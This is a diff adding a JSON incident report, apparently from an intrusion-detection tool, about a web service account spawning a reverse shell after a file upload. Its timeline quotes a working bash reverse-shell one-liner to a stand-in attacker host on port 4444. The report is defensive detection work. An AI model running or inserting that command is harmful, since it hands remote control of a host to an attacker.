@@ -1,0 +1,70 @@
+{
+  "schema_version": "1.0",
+  "incident_id": "INC-1789924220-001",
+  "generated_at": "2026-11-26T15:55:40Z",
+  "pattern": "REVERSE_SHELL_ROGUE_BEACON",
+  "rule_id": "RULE_004",
+  "rule_name": "REVERSE_SHELL_ROGUE_BEACON",
+  "mitre_attack_id": "T1059.004",
+  "primary_actor": "www-data",
+  "target_user": "www-data",
+  "duration_seconds": 10,
+  "risk_score": 100,
+  "severity": "CRITICAL",
+  "event_sources": ["network", "syslog", "process"],
+  "score_breakdown": {
+    "base_weight": 90,
+    "velocity_multiplier": 1.25,
+    "root_multiplier": 1.00,
+    "multi_source_multiplier": 1.20,
+    "frequency_bonus": 0
+  },
+  "description": "Non-interactive/service account spawning interactive shell with active outbound socket",
+  "remediation": "Immediately terminate process tree (kill -9), isolate host from network, analyze payload binary, inspect web server access logs",
+  "timeline": [
+    {
+      "epoch": 1789924215,
+      "timestamp": "2026-09-20 17:10:15",
+      "source": "syslog",
+      "event_type": "WEB_ACCESS",
+      "severity": "WARNING",
+      "user": "www-data",
+      "src_ip": "203.0.113.88",
+      "pid": "2400",
+      "details": "nginx[2400]: 203.0.113.88 - - [20/Sep/2026:17:10:15 +0000] \"POST /api/upload.php HTTP/1.1\" 200 452 \"-\" \"python-requests/2.28\""
+    },
+    {
+      "epoch": 1789924218,
+      "timestamp": "2026-09-20 17:10:18",
+      "source": "syslog",
+      "event_type": "FIREWALL_BLOCK",
+      "severity": "INFO",
+      "user": "system",
+      "src_ip": "203.0.113.88",
+      "pid": "0",
+      "details": "Firewall dropped inbound packet from 203.0.113.88 targeting port 8080 (TCP)"
+    },
+    {
+      "epoch": 1789924220,
+      "timestamp": "2026-09-20 17:10:20",
+      "source": "process",
+      "event_type": "REVERSE_SHELL",
+      "severity": "CRITICAL",
+      "user": "www-data",
+      "src_ip": "local",
+      "pid": "15400",
+      "details": "Suspicious interactive shell spawned by service account: www-data /bin/bash -i >& /dev/tcp/203.0.113.88/4444 0>&1 (PID 15400)"
+    },
+    {
+      "epoch": 1789924225,
+      "timestamp": "2026-09-20 17:10:25",
+      "source": "network",
+      "event_type": "SUSPICIOUS_OUTBOUND",
+      "severity": "CRITICAL",
+      "user": "www-data",
+      "src_ip": "203.0.113.88",
+      "pid": "15400",
+      "details": "Outbound connection established to suspicious port: 192.168.1.50:49210 -> 203.0.113.88:4444 (Proc: bash)"
+    }
+  ]
+}
